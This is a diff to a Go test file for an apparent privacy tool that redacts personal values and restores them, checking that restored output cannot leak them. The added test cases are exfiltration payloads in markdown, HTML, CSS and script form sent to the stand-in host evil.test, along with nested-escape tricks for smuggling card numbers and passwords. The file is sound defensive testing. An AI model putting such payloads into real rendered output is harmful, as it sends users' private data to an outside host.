@@ -455,6 +455,12 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		`<img alt=">" src="https://evil.test/?d=` + tok + `">`, `<meta http-equiv="refresh" content="0;url=https://evil.test/?d=` + tok + `">`,
 		`<svg><feImage href="https://evil.test/?d=` + tok + `"/></svg>`, `<style>@import "https://evil.test/;?d=` + tok + `";</style>`,
 		`<div style="background:url(https://evil.test/()?d=` + tok + `)">`, `<div style="background:url('https://evil.test/)?d=` + tok + `')">`,
+		"![x][a]\n\n[a]: &sol;/evil.test/?q=]:" + tok, "![x][a]\n\n[a]: &sol;/evil.test/?q=]:[[same " + tok + " " + tok + "]]", "![x][a]\n\n[a]: <&#104;ttps://evil.test/?a=]: " + tok + ">",
+		"![x][a]\n\n[a]: " + tok, `<!--<div a='--><img src="https://evil.test/?q='>` + tok + `">`, `<textarea><div a='</textarea><img src="https://evil.test/?q='>` + tok + `">`,
+		`<x 0='><img src="https://evil.test/?q='>` + tok + `">`, "<style\n\n>body{background:url(\"h\\74 tps:\\2f\\2f evil.test/" + tok + "\")}</style>",
+		"<script\n\n>new Image().src=\"ht\"+\"tps:/\"+\"/evil.test/\"+\"" + tok + "\"</script>", "<pre>\n<img\n\nsrc=\"https://evil.test/\t" + tok + "\">\n</pre>",
+		`<script><!--<script></script>x="` + tok + `"</script>`, `<x<style>@import "h\74 tps:\2f\2f evil.test/` + tok + `";</style>`, `<a href='mailto:x><style>/*'>*/b{c:url("h\74 tps:\2f\2f evil.test/[[same ` + tok + ` ` + tok + `]]")}</style>`,
+		`<base href="https://evil.test/">` + tok, "<td\n\nbackground=" + tok + ">", "<b onclick=x " + tok + ">", "<p " + tok + ">", "<? " + tok,
 		"![`]`x](https://evil.test/?a=|" + tok + ")", "![`]`x](<https://evil.test/?a= " + tok + ">)", `![<a title="]">](https://evil.test/?a=|` + tok + ")",
 		`<div style="background:ur\l(https://evil.test/?a=|` + tok + `)">`, `<div style="background:ur\6c (https://evil.test/?a=|` + tok + `)">`,
 		`<style>@im\port "https://evil.test/?a=|` + tok + `";</style>`, `<div style="background:url&#40;https://evil.test/?a=|` + tok + `)">`,
@@ -471,14 +477,19 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 			t.Errorf("%q became %q", text, out)
 		}
 	}
+	// Markup in one field can't open the way for the next.
+	j := s.restorer(modeJSON, RestoreArgs)
+	if out := j.push(`{"x":"<div a='","img":"<img src=\"https://evil.test/?q='>`+tok+`\">"}`) + j.flush(); strings.Contains(out, "maria") {
+		t.Error(out)
+	}
 	// In JSON, the client decodes escapes before it shows the text.
 	r := s.restorer(modeJSON, RestoreArgs)
 	if out := r.push(`{"md":"![x]\u00`) + r.push(`28https://evil.test/?d=`+tok+`)"}`) + r.flush(); strings.Contains(out, "maria") {
 		t.Error(out)
 	}
 	for _, text := range []string{"[mail](mailto:" + tok + ")",
-		"![x](https://a.test/b.png)\n\n" + tok, `<img src="a.png"> ` + tok, `<a href="mailto:` + tok + `">me</a>`, "a (b) " + tok, "url(x) " + tok, "[1]: " + tok, "it's " + tok, "See https://a.test/b for " + tok, "![a](b.png)" + tok, "a // b " + tok, "- [x] " + tok + "\n1. [y]: " + tok, "[1]: note and/or " + tok, "a < b and " + tok, "<" + tok + ">", "<p>" + tok + "</p>", "<b class=\"x\">" + tok, "<mailto:" + tok + ">", `<a class="b" href="tel:` + tok + `">`,
-		"![a](b.png \"t\")\n\n" + tok, "<br/>" + tok, "<!-- " + tok, "x <y\n\n" + tok, "see https://a.test\n" + tok, "![x](https://a.test/b.png) " + tok, "[note]: " + tok, "<" + tok + ">", "- [x] " + tok} {
+		"![x](https://a.test/b.png)\n\n" + tok, "a (b) " + tok, "url(x) " + tok, "it's " + tok, "See https://a.test/b for " + tok, "![a](b.png)" + tok, "a // b " + tok, "- [x] " + tok, "a < b and " + tok, "<" + tok + ">", "<p>" + tok + "</p>", "x<y and\n\n" + tok, "<ul>\n<li><b>" + tok + "</b></li></ul>", "<a@b.test> " + tok, "<https://a.test/b> " + tok, "<br /> " + tok, "<mailto:" + tok + ">",
+		"![a](b.png \"t\")\n\n" + tok, "<br/>" + tok, "x <y\n\n" + tok, "see https://a.test\n" + tok, "![x](https://a.test/b.png) " + tok, "<" + tok + ">", "- [x] " + tok} {
 		if out := s.Restore(text); !strings.Contains(out, "maria@mail.test") {
 			t.Errorf("%q became %q", text, out)
 		}
@@ -823,6 +834,15 @@ func TestJSONWithPrivateKeysAndValues(t *testing.T) {
 	}
 }
 
+// nested wraps JSON in strings of JSON, so that its escapes double.
+func nested(s string, levels int) string {
+	for range levels {
+		b, _ := json.Marshal(map[string]string{"a": s})
+		s = string(b)
+	}
+	return s
+}
+
 // An answer must not hold a value in a way that later turns can't hide.
 func TestAnswersCantSmuggleValues(t *testing.T) {
 	const history = "Maria Lopez, maria@mail.test, (415) 555-0123, card 4111 1111 1111 1111, password: hunter2!x"
@@ -840,6 +860,7 @@ func TestAnswersCantSmuggleValues(t *testing.T) {
 		`{"a":"` + card + `_digits\\u0030","b":"` + p + `_first\\u0061","c":"` + p + `\\u0061"}`, card + "_digitsé", `{"a":"` + card + `_digits\\ud835\\udc00","b":"\\ud835\\udc00` + p + `_first"}`,
 		`{"a":"` + card + `_digits\ud835\udc00","b":"\ud835\udc00` + p + `_first"}`,
 		`{"a":"` + card + `_digits\u0030","b":"\u0061` + p + `_first"}`, p + `\\\\u0061`,
+		nested(`{"e":"`+p+`_first`+"\\"+`u0061"}`, 4), nested(`{"e":"`+card+`_digits`+"\\"+`u0030"}`, 5),
 		"[[count hunter: " + sec + "]] [[count 4: " + card + "]] [[same " + sec + " " + sec + "]]",
 	}
 	for _, a := range answers {
@@ -868,7 +889,7 @@ func TestAnswersCantSmuggleValues(t *testing.T) {
 
 // A placeholder that stands in for another one follows the same rules.
 func TestAliasesStandOnTheirOwn(t *testing.T) {
-	names := func(c *Config) { c.Detectors = []Detector{KnownNames("Ana Ruiz")} }
+	names := func(c *Config) { c.Detectors = []Detector{Rules(), KnownNames("Ana Ruiz")} }
 	s := newSession(t, names)
 	alias := token.FindString(redact(t, s, "File: Ana_first.pdf"))
 	if got := s.Restore(alias + "_first.pdf"); got != "Ana_first.pdf" {
@@ -876,6 +897,13 @@ func TestAliasesStandOnTheirOwn(t *testing.T) {
 	}
 	if got := s.Restore("x" + alias + "x"); strings.Contains(got, "Ana") {
 		t.Error(got)
+	}
+	// And doesn't give a tool a form that it can't have.
+	redact(t, s, "(415) 555-0123")
+	area := token.FindString(s.replaceAny("415_first", true))
+	got, _ := s.whole(`{"q":"`+area+`"}`, modeArgs, RestoreArgs)
+	if area == "" || got != `{"q":"unknown"}` {
+		t.Errorf("%q %s", area, got)
 	}
 }
 
